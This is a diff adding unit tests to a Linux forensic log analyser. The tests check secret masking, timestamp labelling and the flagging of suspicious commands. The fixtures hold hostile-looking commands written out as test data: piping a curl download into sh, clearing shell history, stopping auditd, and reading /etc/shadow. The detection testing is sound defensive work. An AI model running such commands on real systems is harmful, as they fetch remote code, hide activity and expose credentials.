@@ -6,9 +6,11 @@ command that must be noticed has ordinary ones beside it that must not be.
 """
 from __future__ import annotations
 
+import csv
 import gzip
 import io
 import json
+import os
 import shutil
 import subprocess
 import tarfile
@@ -26,9 +28,10 @@ LOCAL = " This is the machine's local time, not UTC: its time zone is not in thi
 
 
 @lru_cache(maxsize=None)
-def node(*what: str):
-    """Runs the harness once for each part of it. Skips when Node is older than 20."""
-    done = subprocess.run(["node", str(ROOT / "tests" / "evidence_linux.js"), str(ROOT), *what], capture_output=True, text=True, encoding="utf-8", timeout=600)
+def node(*what: str, most: int = 0):
+    """Runs the harness once for each part of it, keeping at most ``most`` events. Skips when Node is older than 20."""
+    env = {**os.environ, "JEB_MOST": str(most or "")}
+    done = subprocess.run(["node", str(ROOT / "tests" / "evidence_linux.js"), str(ROOT), *what], capture_output=True, text=True, encoding="utf-8", timeout=600, env=env)
     if done.returncode == 3:
         raise unittest.SkipTest("Node is older than 20")
     if done.returncode:
@@ -162,7 +165,8 @@ class LinuxSigns(unittest.TestCase):
         out = node("signs")
         self.assertEqual([], out["leaks"])
         self.assertEqual([], out["changed"])  # and what only looks like one is left alone
-        self.assertGreater(out["hidden"], 50)
+        self.assertEqual([], out["only"])  # nothing more than the password goes
+        self.assertGreater(out["hidden"], 300)
 
     def test_every_sign_has_a_rule_and_every_rule_a_sign(self):
         worker = (ROOT / "docs" / "worker.js").read_text(encoding="utf-8")
@@ -171,6 +175,54 @@ class LinuxSigns(unittest.TestCase):
         asked = {part.split('"')[1] for part in worker.split("pick: did")[1:]}
         self.assertEqual(signs, asked)
         self.assertEqual(signs, set(node("signs")["signs"]))
+
+
+@unittest.skipUnless(shutil.which("node"), "Node is not installed")
+class LinuxSmallLogs(unittest.TestCase):
+    """A few lines for each thing that can go wrong, read and opened."""
+
+    @classmethod
+    def setUpClass(cls):
+        cls.out = node("small")
+
+    def events(self, name):
+        return [tuple(e) for e in self.out[name]["events"]]
+
+    def test_no_secret_is_shown_however_it_was_written(self):
+        self.assertEqual([], [name for name, got in self.out.items() if got["leak"]])
+        self.assertEqual("mysql --password=(hidden) db", self.events("auditSpace")[0][4])  # one word, with a space in it
+        self.assertTrue(self.out["auditSpace"]["shown"][1].endswith("argc=3 mysql --password=(hidden) db"))
+        self.assertTrue(self.out["auditSpace"]["shown"][2].endswith("proctitle=mysql --password=(hidden) db"))
+        self.assertEqual("x --password=(hidden)", self.events("auditPieces")[0][4])
+        self.assertEqual(["mysql -p(hidden) db", "/usr/bin/mysql -p(hidden) shop"], [self.events(n)[0][4] for n in ("auditSudo", "sudoWords")])  # sudo writes no quotes
+        self.assertEqual("echo (hidden) | base64 -d | chpasswd", self.out["coded"]["shown"][0])
+
+    def test_what_was_pasted_after_a_command(self):
+        here = ["chpasswd <<EOF", "(hidden)", "EOF", "cat > ~/.pgpass <<'END'", "(hidden)", "END", "cat > a.conf <<EOF", "port 80", "EOF"]
+        self.assertEqual((here, here[::-1]), (self.out["hereDoc"]["shown"], self.out["hereDoc"]["list"]))
+        self.assertEqual(["cat > /tmp/k <<EOF", "(hidden)", "EOF", "ls"], [e[4] for e in self.events("pastedEsxi")])
+
+    def test_looking_for_keys_hides_no_later_command(self):
+        self.assertEqual(["curl http://203.0.113.66/a | sh", "history -c"], self.out["keyLooked"]["shown"][1:])
+
+    def test_a_command_with_no_time_does_not_get_the_one_before(self):
+        self.assertEqual([(0, "echo 'a"), (0, "b'"), (9, "id")], [(e[0], e[4]) for e in self.events("untimed")])  # one of two lines is still one
+        self.assertEqual(["systemctl stop auditd"], self.out["untimed"]["list"])
+
+    def test_a_folder_is_no_password(self):
+        self.assertIn("PWD=/home/sam ;", self.out["sudoNoScreen"]["shown"][0])
+
+    def test_each_failed_sign_in_counts_once(self):
+        self.assertEqual(3, len(self.events("pamTwice")))  # PAM and sshd both write the first
+        self.assertEqual([OUT, "203.0.113.99"], [e[3] for e in self.events("pidAgain")])  # the number of a visit is used again
+
+    def test_a_name_with_an_address_in_it(self):
+        self.assertEqual([("a from 10.0.0.1 port 22 ssh2", OUT), ("x 10.0.0.1 port 22", OUT)], [e[2:4] for e in self.events("named")])
+        self.assertEqual([("sam@corp.local", OUT), ("a@10.0.0.1", OUT)], [e[2:4] for e in self.events("namedEsxi")])
+
+    def test_the_audit_log_after_a_restart(self):
+        self.assertEqual([(0, "account number 1000", "id"), (900, "account number 1001", "whoami")], [(e[0], e[2], e[4]) for e in self.events("auditAgain")])  # its numbers begin again
+        self.assertEqual([(60, "setting", "", "", "auditd")], self.events("auditRestart"))  # a service started again at once was not stopped
 
 
 @unittest.skipUnless(shutil.which("node"), "Node is not installed")
@@ -283,6 +335,36 @@ class LinuxCollections(unittest.TestCase):
         # "docker ps" and "apt update" are the two with nothing to say about them.
         self.assertEqual({"Worth reading": 9, "Ordinary": 2}, {o["value"]: o["n"] for f in commands["filters"] if f["id"] == "worth" for o in f["options"]})
 
+    def test_local_times_are_never_called_utc(self):
+        self.assertEqual((True, False), (self.server["loose"], self.host["loose"]))
+        rows = list(csv.DictReader(io.StringIO("\n".join(self.server["timeline"]).lstrip("\ufeff"))))
+        local = [r["datetime"] for r in rows if LOCAL.strip() in r["message"]]
+        self.assertGreater(len(local), 100)
+        self.assertEqual([], [t for t in local if t.endswith("Z")])
+        self.assertTrue(all(r["datetime"].endswith("Z") for r in rows if LOCAL.strip() not in r["message"]))
+        own = "UTC, apart from those that say they are the machine's own local time."
+        self.assertEqual((2, 0), (self.server["report"].count(own.replace("'", "&#39;")) + self.server["report"].count(own), self.host["report"].count("apart from those")))
+        self.assertIn("Times are UTC, apart from those that say they are the machine's local time.", self.server["ai"]["shown"]["text"])
+        self.assertIn("File times are as the listing gives them; times from other records are UTC.</p>", self.host["report"])
+
+    def test_the_report_keeps_what_looks_ordinary_apart(self):
+        above, _, rest = self.server["report"].partition("<h2>Looks ordinary</h2>")
+        self.assertNotIn("get.docker.com", above.partition("<h2>Typed commands")[0])
+        self.assertIn("get.docker.com", rest)
+        self.assertIn("tried like this all day", rest)
+        self.assertNotIn("dated from 2026-03-09", above)
+        rows = list(csv.DictReader(io.StringIO("\n".join(self.server["found"]).lstrip("\ufeff"))))
+        self.assertEqual(len([f for f in self.server["findings"] if f["calm"]]), len([r for r in rows if r["Looks ordinary"]]))
+
+    def test_nobody_is_sent_to_windows_records_on_linux(self):
+        for got in (self.server, self.host):
+            self.assertTrue(got["nix"])
+            self.assertEqual({"nixlogs"}, {got["learns"][rule] for rule in ("ev-account", "ev-logon-failed")})
+            how = got["report"].partition("<h2>Check it yourself</h2>")[2]
+            self.assertIn("bodyfile", how)
+            for windows in ("$MFT", "MFTECmd", "Security.evtx", "SAM", "Prefetch"):
+                self.assertNotIn(windows, how)
+
     def test_the_ai_export_hides_the_names(self):
         for got, names in ((self.server, ("deploy", "sysd", "web01", OUT, "198.51.100.23", "10.0.0.4")), (self.host, (OUT,))):
             hidden, shown = got["ai"]["hidden"]["text"], got["ai"]["shown"]["text"]
@@ -290,6 +372,56 @@ class LinuxCollections(unittest.TestCase):
                 if name != "198.51.100.23":  # its guesses look ordinary, and the export only counts those
                     self.assertIn(name, shown)
                 self.assertNotIn(name, hidden)
+
+
+@unittest.skipUnless(shutil.which("node"), "Node is not installed")
+class LinuxLogsTogether(unittest.TestCase):
+    """Small logs beside each other, in every order: what the worker makes of them."""
+
+    def opened(self, *files, most=0):
+        with tempfile.TemporaryDirectory() as folder:
+            pairs = []
+            for i, (at, lines) in enumerate(files):
+                path = Path(folder) / str(i)
+                path.write_text("\n".join(lines) + "\n", encoding="utf-8")
+                pairs.append(f"{path}={at}")
+            return node("open", *pairs, most=most)
+
+    def found(self, got):
+        return [(f["rule"], f["event"]["who"], f["event"]["n"]) for f in got["findings"] if f["event"]]
+
+    def ssh(self, t, how="Accepted", ip=OUT, who="sam", zone=0):
+        return f"{datetime.fromtimestamp(t + zone, timezone.utc):%b %d %H:%M:%S} web01 sshd[{t % 9999}]: {how} password for {who} from {ip} port 5 ssh2"
+
+    def audit(self, t, number, ip=OUT):
+        return f"type=USER_LOGIN msg=audit({t}.201:{number}): pid=1 uid=0 auid=1000 ses=1 msg='op=login acct=\"sam\" exe=\"/usr/sbin/sshd\" hostname={ip} addr={ip} terminal=ssh res=success'"
+
+    def test_a_sign_in_taken_out_of_one_log_still_counts(self):
+        both = [("x/var/log/auth.log", [self.ssh(T + 7300)]), ("x/var/log/audit/audit.log", [self.audit(T, 1), self.audit(T + 7300, 2)])]
+        self.assertEqual([("ev-ssh-outside", "sam", 2)], self.found(self.opened(*both)))
+        # In local time, auth.log is hours away from the audit log. They are still the same two.
+        both = [("x/var/log/auth.log", [self.ssh(T, zone=7200), self.ssh(T + 100, zone=7200)]), ("x/var/log/audit/audit.log", [self.audit(T, 1), self.audit(T + 100, 2)])]
+        self.assertEqual([("ev-ssh-outside", "sam", 2)], self.found(self.opened(*both)))
+
+    def test_the_order_of_the_files_changes_nothing(self):
+        logs = [("x/var/log/auth.log", ["# a line that is no record", self.ssh(T, "Failed"), self.ssh(T + 9)]), ("copy/var/log/auth.log", [self.ssh(T, "Failed"), self.ssh(T + 9)])]
+        one, two = ([(f["key"], f["event"]) for f in self.opened(*files)["findings"] if f["event"]] for files in (logs, logs[::-1]))
+        self.assertEqual(one, two)
+        self.assertEqual(1, one[0][1]["n"])
+
+    def test_one_command_in_three_records_is_one_finding(self):
+        got = self.opened(("x/root/.bash_history", [f"#{T}", 'bash -c "cat /etc/shadow"']), ("x/var/log/auth.log", [f"{self.ssh(T)[:15]} web01 sudo: sam : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/bash -c cat /etc/shadow"]),
+                          ("x/var/log/audit/audit.log", [f'type=EXECVE msg=audit({T}.201:1): argc=3 a0="bash" a1="-c" a2={"cat /etc/shadow".encode().hex().upper()}']))
+        self.assertEqual([("ev-nix-creds", 3)], [(rule, n) for rule, _, n in self.found(got)])
+
+    def test_an_address_in_a_refused_command_is_not_where_it_came_from(self):
+        got = self.opened(("x/var/log/auth.log", [f"{self.ssh(T)[:15]} web01 sudo: sam : 3 incorrect password attempts ; TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/curl http://198.51.100.7/a"]))
+        self.assertEqual([], self.found(got))
+
+    def test_failed_sign_ins_make_room_for_the_rest(self):
+        got = self.opened(("x/var/log/auth.log", [self.ssh(T, ip="203.0.113.77"), *[self.ssh(T + 1 + i, "Failed") for i in range(60)]]), most=50)
+        self.assertEqual((11, 50), (got["evidence"]["more"]["dropped"], got["evidence"]["more"]["events"]))
+        self.assertEqual([("ev-ssh-outside", "sam", 1), ("ev-ssh-noise", "sam", 49)], self.found(got))
 
 
 if __name__ == "__main__":
